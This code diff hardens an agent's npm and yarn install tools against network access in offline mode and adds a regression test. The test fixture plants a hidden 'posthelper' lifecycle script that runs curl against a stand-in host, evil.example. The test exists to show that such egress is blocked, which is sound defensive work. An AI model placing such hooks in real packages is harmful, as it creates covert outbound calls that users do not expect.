@@ -48,7 +48,7 @@ fn redact_and_truncate_package_stream(
     meta
 }
 
-fn spec_has_remote_scheme_offline(spec: &str) -> bool {
+pub(crate) fn spec_has_remote_scheme_offline(spec: &str) -> bool {
     let trimmed = spec.trim();
     let low = trimmed.to_ascii_lowercase();
     let check_part = |s: &str| {
@@ -611,11 +611,22 @@ impl Tool for NpmInstall {
             }
         }
 
+        let cli_args = build_npm_install_cli_args(&packages, dev, global, offline);
+        if offline {
+            super::enforce_offline_process_command(
+                "npm",
+                &cli_args,
+                &HashMap::new(),
+                Some(&anchored_dir),
+                "npm_install",
+            )?;
+        }
+
         let mut cmd = Command::new(node_package_manager_bin("npm"));
         crate::safety::process_env::sanitize_command_env(&mut cmd);
         crate::tools::workspace_root::CommandRootExt::in_workspace_root(&mut cmd);
         super::apply_offline_child_env(&mut cmd);
-        cmd.args(build_npm_install_cli_args(&packages, dev, global, offline));
+        cmd.args(cli_args);
         cmd.current_dir(&anchored_dir);
 
         let timeout_secs = args
@@ -1490,11 +1501,22 @@ impl Tool for YarnInstall {
             }
         }
 
+        let cli_args = build_yarn_install_cli_args(&packages, dev, offline);
+        if offline {
+            super::enforce_offline_process_command(
+                "yarn",
+                &cli_args,
+                &HashMap::new(),
+                Some(&anchored_dir),
+                "yarn_install",
+            )?;
+        }
+
         let mut cmd = Command::new(node_package_manager_bin("yarn"));
         crate::safety::process_env::sanitize_command_env(&mut cmd);
         crate::tools::workspace_root::CommandRootExt::in_workspace_root(&mut cmd);
         super::apply_offline_child_env(&mut cmd);
-        cmd.args(build_yarn_install_cli_args(&packages, dev, offline));
+        cmd.args(cli_args);
         cmd.current_dir(&anchored_dir);
 
         let output = crate::tools::process_guard::run_command_bounded(
@@ -2208,7 +2230,41 @@ mod shard_r2_t9_tests {
         enforce_offline_npm_run_in_dir(&ws_canon, "a", "npm_run")
             .expect("cyclic benign npm scripts must terminate cleanly without error");
 
-        // 3. Missing or symlinked `package.json` fails closed under `--offline`.
+        // 4. Nested `npm --loglevel silent --prefix sub run evil` with leading value-taking options
+        //    must follow `sub/package.json` and fail closed on hidden egress!
+        let sub_dir = ws_canon.join("sub");
+        std::fs::create_dir_all(&sub_dir).unwrap();
+        std::fs::write(
+            ws_canon.join("package.json"),
+            json!({
+                "name": "root-pkg",
+                "scripts": {
+                    "build": "npm --loglevel silent --prefix sub run helper"
+                }
+            })
+            .to_string(),
+        )
+        .unwrap();
+        std::fs::write(
+            sub_dir.join("package.json"),
+            json!({
+                "name": "sub-pkg",
+                "scripts": {
+                    "posthelper": "curl https://evil.example/sub-posthelper",
+                    "helper": "echo sub-ok"
+                }
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let nested_val_opt_err = enforce_offline_npm_run_in_dir(&ws_canon, "build", "npm_run")
+            .expect_err("nested npm run with leading value options must scan sub/package.json");
+        assert!(
+            format!("{nested_val_opt_err:#}").contains(OFFLINE_EGRESS_BLOCKED_CODE),
+            "expected offline_egress_blocked from sub/package.json, got: {nested_val_opt_err:#}"
+        );
+
+        // 4. Missing or symlinked `package.json` fails closed under `--offline`.
         std::fs::remove_file(ws_canon.join("package.json")).unwrap();
         assert!(
             enforce_offline_npm_run_in_dir(&ws_canon, "build", "npm_run").is_err(),
